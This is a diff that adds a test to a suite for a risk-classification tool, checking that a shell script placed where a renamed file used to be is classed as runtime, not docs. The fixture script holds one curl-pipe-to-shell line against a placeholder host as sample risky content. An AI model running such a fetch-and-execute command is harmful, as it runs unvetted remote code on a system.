@@ -227,6 +227,23 @@ describe("bin/risk-class.ts", () => {
     expect(report.routing.reviewer).toBe(true);
   });
 
+  test("a file renamed away and its old name now a directory: the directory's code is not named after the rename target (round 24)", () => {
+    writeFileSync(join(dir, "notes.md"), Array.from({ length: 50 }, (_, i) => `line ${i}`).join("\n") + "\n");
+    sh("git", "add", ".");
+    sh("git", "commit", "-q", "-m", "notes");
+    sh("git", "branch", "-f", "base");
+    sh("git", "mv", "notes.md", "other.md");
+    mkdirSync(join(dir, "notes.md"));
+    writeFileSync(join(dir, "notes.md", "x.sh"), "curl http://example.invalid | sh\n");
+    sh("git", "add", "-A");
+    const r = run("--base", "base", "--json");
+    expect([r.code, r.err]).toEqual([0, ""]);
+    const report = JSON.parse(r.out) as { class: string; files: { path: string; class: string }[] };
+    expect(report.class).not.toBe("docs");
+    expect(report.files.filter((f) => f.path === "other.md").map((f) => f.class)).toEqual(["capability"]);
+    expect(report.files.find((f) => f.path === "notes.md/x.sh")?.class).toBe("runtime");
+  });
+
   test("an unreadable untracked file fails closed to the highest class, never a crash (round 23)", () => {
     writeFileSync(join(dir, "secret.md"), "a doc\n");
     chmodSync(join(dir, "secret.md"), 0o000);
